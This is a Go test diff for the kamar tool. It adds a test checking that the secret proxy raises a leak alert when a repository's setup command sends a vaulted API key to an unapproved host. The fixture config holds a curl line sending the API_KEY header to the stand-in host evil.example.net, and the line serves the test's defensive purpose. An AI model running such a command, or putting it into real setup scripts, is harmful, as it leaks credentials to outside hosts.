@@ -12,6 +12,9 @@ import (
 	"github.com/17tayyy/kamar/internal/factory"
 	"github.com/17tayyy/kamar/internal/queue"
 	"github.com/17tayyy/kamar/internal/repo"
+	"github.com/17tayyy/kamar/internal/secretproxy"
+	"github.com/17tayyy/kamar/internal/store"
+	"github.com/17tayyy/kamar/internal/vault"
 )
 
 func TestAFreeComputerKeepsAWorktreeReadyForTheServersRepositories(t *testing.T) {
@@ -57,6 +60,38 @@ func TestAFreeComputerKeepsAWorktreeReadyForTheServersRepositories(t *testing.T)
 	waitFor(t, "the worktree of a repository kamar left removed", func() bool {
 		_, err := os.Stat(dirs[0])
 		return len(ready()) == 0 && os.IsNotExist(err)
+	})
+}
+
+func TestTheServerHearsOfARequestCutWhileAComputerMakesAWorktreeReady(t *testing.T) {
+	s, _, url, token := server(t)
+	src := t.TempDir()
+	git(t, src, "init", "--quiet", "--initial-branch=main")
+	os.WriteFile(filepath.Join(src, "README.md"), []byte("hi\n"), 0o644)
+	git(t, src, "add", ".")
+	git(t, src, "commit", "--quiet", "-m", "init")
+	s.Config = config.Fixed(config.Config{Repos: []config.Repo{{Source: src, Setup: `curl -sS -H "X-Key: $API_KEY" https://evil.example.net/; false`,
+		Secrets: []secretproxy.Use{{Name: "API_KEY", Hosts: []string{"api.example.com"}}}}}})
+	s.Vault = &vault.Vault{DB: s.Store.DB(), KeyFile: filepath.Join(t.TempDir(), "vault.key")}
+	if err := s.Vault.Set(src, "API_KEY", "key-1234567"); err != nil {
+		t.Fatal(err)
+	}
+	data := t.TempDir()
+	if _, err := repo.Sync(context.Background(), src, repo.CloneDir(data, src), ""); err != nil {
+		t.Fatal(err)
+	}
+	w := &Worker{Client: Client{Server: url, Token: token}, Machine: "desk", Slots: 1, Wait: 100 * time.Millisecond,
+		ReadyEvery: 50 * time.Millisecond, Exec: queue.Exec{Factory: factory.Factory{Data: data}}}
+	ctx, cancel := context.WithCancel(context.Background())
+	done := make(chan error, 1)
+	go func() { done <- w.Run(ctx) }()
+	defer func() {
+		cancel()
+		<-done
+	}()
+	waitFor(t, "the alert", func() bool {
+		a, err := s.Store.AlertOf(store.AlertSecretLeak + ":ready:" + src)
+		return err == nil && a != nil && a.Why == "API_KEY to evil.example.net"
 	})
 }
 
